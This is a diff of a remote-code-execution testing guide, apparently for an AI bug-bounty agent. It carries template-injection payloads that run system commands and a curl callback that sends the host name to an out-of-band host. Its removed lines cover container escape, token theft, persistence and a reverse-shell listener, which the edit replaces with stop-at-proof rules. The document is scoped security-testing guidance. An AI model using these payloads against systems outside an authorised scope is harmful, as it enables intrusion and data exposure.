@@ -98,10 +98,10 @@ curl https://xyz.oast.fun/$(hostname)
 
 Identify server-side template engines: Jinja2/Twig/Blade/Freemarker/Velocity/Thymeleaf/EJS/Handlebars/Pug
 
-**Minimal Probes**
+**Minimal Probes** (fingerprinting and per-version gadgets: `ssti`)
 ```
-Jinja2: {{7*7}} → {{cycler.__init__.__globals__['os'].popen('id').read()}}
-Twig: {{7*7}} → {{_self.env.registerUndefinedFilterCallback('system')}}{{_self.env.getFilter('id')}}
+Jinja2: {{7*7}} → {{lipsum.__globals__.os.popen('id').read()}}
+Twig 2/3 (no sandbox): {{7*7}} → {{['id']|filter('system')}}
 Freemarker: ${7*7} → <#assign ex="freemarker.template.utility.Execute"?new()>${ ex("id") }
 EJS: <%= global.process.mainModule.require('child_process').execSync('id') %>
 ```
@@ -110,8 +110,8 @@ EJS: <%= global.process.mainModule.require('child_process').execSync('id') %>
 
 **Java**
 - Gadget chains via CommonsCollections/BeanUtils/Spring
-- Tools: ysoserial
-- JNDI/LDAP chains (Log4Shell-style) when lookups are reachable
+- Tools: `ysoserial` (prove with `URLDNS` to an interactsh host first: no gadget needed, DNS hit = deserialization), `phpggc` for PHP (`/opt/phpggc`)
+- JNDI/LDAP chains (Log4Shell-style) when lookups are reachable (`jndi_injection`)
 
 **.NET**
 - BinaryFormatter/DataContractSerializer
@@ -156,25 +156,20 @@ pop graphic-context
 - `gopher://` to php-fpm (build FPM records to invoke system/exec)
 
 **Redis**
-- `gopher://` write cron/authorized_keys or webroot
-- Module load when allowed
+- `gopher://` reaches it; proof is a harmless command's reply (`INFO server`, `PING`) — writing cron, `authorized_keys`, the webroot or loading a module changes the target and is not needed
 
 **Admin Interfaces**
 - Jenkins script console, Spark UI, Jupyter kernels reachable internally
 
-### Container and Kubernetes
+### Container and Kubernetes — describe, do not escape
 
-**Docker**
-- From app RCE, inspect `/.dockerenv`, `/proc/1/cgroup`
-- Enumerate mounts and capabilities: `capsh --print`
-- Abuses: mounted docker.sock, hostPath mounts, privileged containers
-- Write to `/proc/sys/kernel/core_pattern` or mount host with `--privileged`
-
-**Kubernetes**
-- Steal service account token from `/var/run/secrets/kubernetes.io/serviceaccount`
-- Query API for pods/secrets; enumerate RBAC
-- Talk to kubelet on 10250/10255; exec into pods
-- Escalate via privileged pods, hostPath mounts, or daemonsets
+After a proven RCE, one read-only look decides how you describe the blast
+radius: `ls /.dockerenv`, `cat /proc/1/cgroup`, `ls /var/run/secrets/kubernetes.io/serviceaccount/`,
+`ls -l /var/run/docker.sock`. Report what exists (a service-account token,
+a mounted docker socket, privileged mode) as impact. Do not read the token, call
+the Kubernetes API or kubelet, touch the docker socket or `core_pattern`: those
+are escapes into infrastructure the program did not ask you to compromise
+(`host/sandbox_escape` §1 for the fingerprints).
 
 ## Bypass Techniques
 
@@ -187,33 +182,18 @@ pop graphic-context
 - Windows variations (PowerShell vs CMD)
 - Constrained language bypasses
 
-## Post-Exploitation
+## After execution — stop at proof
 
-**Privilege Escalation**
-- `sudo -l`; SUID binaries; capabilities (`getcap -r / 2>/dev/null`)
-
-**Persistence**
-- cron/systemd/user services; web shell behind auth
-- Plugin hooks; supply chain in CI/CD
-
-**Lateral Movement**
-- SSH keys, cloud metadata credentials, internal service tokens
+No privilege escalation, persistence, lateral movement, credential reads or
+cloud-metadata calls on a bug-bounty target (`exploitation/post_exploitation`).
+One harmless command proves RCE; everything beyond it adds risk and no payout.
 
 ## Testing Methodology
 
 1. **Identify sinks** - Command wrappers, template rendering, deserialization, file converters, report generators, plugin hooks
 2. **Establish oracle** - Timing, DNS/HTTP callbacks, or deterministic output diffs (length/ETag)
-3. **Confirm context** - User, working directory, PATH, shell, SELinux/AppArmor, containerization
-4. **Map boundaries** - Read/write locations, outbound egress
-5. **Progress to control** - File write, scheduled execution, service restart hooks
-
-## Validation
-
-1. Provide a minimal, reliable oracle (DNS/HTTP/timing) proving code execution
-2. Show command context (uid, gid, cwd, env) and controlled output
-3. Demonstrate persistence or file write under application constraints
-4. If containerized, prove boundary crossing attempts (host files, kube APIs) and whether they succeed
-5. Keep PoCs minimal and reproducible across runs and transports
+3. **Confirm context** - one command: `id; hostname` (Windows: `whoami & hostname`)
+4. **Stop and report** - the oracle pair, the command output, the request
 
 ## False Positives
 
@@ -221,12 +201,6 @@ pop graphic-context
 - Filtered execution of a limited command subset with no attacker-controlled args
 - Sandboxed interpreters executing in a restricted VM with no IO or process spawn
 - Simulated outputs not derived from executed commands
-
-## Impact
-
-- Remote system control under application user; potential privilege escalation to root
-- Data theft, encryption/signing key compromise, supply-chain insertion, lateral movement
-- Cluster compromise when combined with container/Kubernetes misconfigurations
 
 ## Pro Tips
 
@@ -240,10 +214,14 @@ pop graphic-context
 
 ## Tooling
 
-- Reverse-shell listener: `ncat -lvnp 4444` (in the sandbox; `ncat` is the
-  netcat variant that ships in the image). Pair with a one-shot shell
-  payload only when OAST + selective reads are insufficient — never
-  drop a persistent shell when a single targeted command will prove it.
+- No reverse shells: the sandbox sits behind NAT, nothing on the internet can
+  connect back to it, and a shell is never needed for proof. Use output in the
+  response, an interactsh DNS/HTTP callback carrying the output, or timing.
+- `commix -r req.txt -p <param> --batch --level=2 --technique=t,f` for
+  systematic command-injection probing (time and file-based only, no shell
+  stagers); confirm its hit by hand with the marker probe below.
+- `ysoserial`, `phpggc` (`/opt/phpggc`) for deserialization payloads
+  (`exploitation/deserialization_gadgets`).
 
 ## Probe → signal
 
@@ -259,8 +237,6 @@ Prove execution with a **harmless, unique** marker, never a shell first.
 | Deserialization | see `insecure_deserialization` / `exploitation/deserialization_gadgets` | |
 | File upload / write | executable written to webroot | see `insecure_file_uploads` |
 | Known product CVE | version-gated PoC | see `exploitation/version_1day` |
-
-Use `commix --url ... --batch --level=2` for systematic command-injection probing at low rate.
 
 ## Real-world patterns
 
@@ -286,12 +262,9 @@ Patterns the highest-paid public reports in this class share (query `search_disc
 - One command, harmless output: `id`, `hostname`, `whoami` (Windows), or a marker computation. Capture via `evidence_steps` (`expect: "uid="`).
 - Fingerprint the context (container vs host — `host/sandbox_escape` §1) before claiming "server compromise".
 - Cleanup notes and the `untested` line from `exploitation/post_exploitation`.
+- Blind: a DNS hit whose label carries command output (`$(whoami)`) beats a bare delay.
 
 ## Triage reality
 
 - Rejected: "RCE" in your own sandbox/notebook feature by design, client-side code execution called RCE, self-only execution in a browser.
 - Critical: any server-side command/code execution on the target's infrastructure; pre-auth raises payouts substantially.
-
-## Summary
-
-RCE is a property of the execution boundary. Find the sink, establish a quiet oracle, and escalate to durable control only as far as necessary. Validate across transports and environments; defenses often differ per code path.
